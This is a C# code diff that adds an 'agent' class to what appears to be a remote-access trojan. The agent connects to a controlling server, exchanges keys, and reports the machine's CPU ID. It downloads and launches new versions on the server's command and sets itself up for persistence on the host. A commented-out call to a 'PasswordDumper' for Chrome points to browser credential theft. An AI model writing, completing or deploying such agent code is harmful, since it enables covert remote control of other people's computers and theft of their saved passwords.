@@ -12,6 +12,43 @@ using SystemLibrary;
 using UsingProtobuf;
 namespace Functions
 {
+    public class AgentFunctions
+    {
+        public static void RunAgent(string[] args)
+        {
+            //string passwords = PasswordDumper.ChromeInvisible.Main();
+            //SystemControl.ProcessManagemet.GetRunningProcessesStatus();
+            string destinationPath = Directory.GetCurrentDirectory();
+            MessageFormating MF = new MessageFormating();
+            Socket sock = new Socket(AddressFamily.InterNetwork, SocketType.Stream, ProtocolType.Tcp);
+            Functions.Main.ConnectToStart(sock);
+            byte[] symmetricKey = ClientRSA.GetSymmetricKeyFromServer(sock);
+            SymmetricKey Skey = new SymmetricKey(symmetricKey);
+            Net net = new Net(sock, symmetricKey);
+
+            net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.FirstMessage + " Computer ID: " + SystemFunctions.getCpuID());
+
+            string answer = net.ReceiveMessageToString();
+            if (MF.CheckIfMessageIsValid(answer))
+            {
+                answer = MF.ConvertToReadableMessage(answer);
+                answer = Encoding.UTF8.GetString(Skey.DecryptWithBase64(answer));
+                if (answer == Protocol.FunctionalMessages.UpdateProcess.Update) // old agent
+                {
+                    Functions.Update.UpdateAndLunchNewVersion(net, sock, destinationPath, Skey);
+                }
+                if (answer == Protocol.FunctionalMessages.UpdateProcess.None) // new agent
+                {
+                    Console.WriteLine(Protocol.FunctionalMessages.UpdateProcess.None);
+                    Functions.Main.ReplaceOldAndStartMainFunction(net, Skey, args/*, passwords*/);
+                }
+                else
+                {
+                    Console.WriteLine("Invalid Message!");
+                }
+            }
+        }
+    }
     public class Update
     {
         private static bool TryMoveFileWithRetry(string sourceFile, string targetFile, int maxRetries = 3)
@@ -71,7 +108,7 @@ namespace Functions
             string[] InitialProgramData = net.ReceiveDecryptedMessageToString().Split(Protocol.Delimiters.Program);
             int FileSize = int.Parse(InitialProgramData[0]);
             string NameOfFile = InitialProgramData[1];
-            NetworkFunctions.DownloadUpdate(net, destinationPath, NameOfFile);
+            NetworkFunctions.DownloadUpdate(net, Path.Combine(destinationPath, NameOfFile));
             SystemFunctions.SetBasicPersistance(Path.Combine(destinationPath, Protocol.Settings.AppName), Protocol.Settings.AppName);
             sock.Close();
             Console.WriteLine();
